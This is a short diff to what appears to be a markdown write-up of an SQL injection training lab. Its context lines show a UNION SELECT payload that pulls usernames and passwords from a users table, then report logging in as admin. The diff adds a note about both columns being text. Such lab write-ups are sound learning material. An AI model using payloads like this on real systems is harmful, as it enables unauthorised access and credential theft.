@@ -68,3 +68,5 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 **5. Extract Data & Login:**
 *   Payload: `' UNION SELECT username_yyyy, password_zzzz FROM users_xxxxxx--+`
 *   Result: Extracted admin credentials and logged in to solve the lab.
+
+ "Both columns returned 'abc', meaning both are text columns."
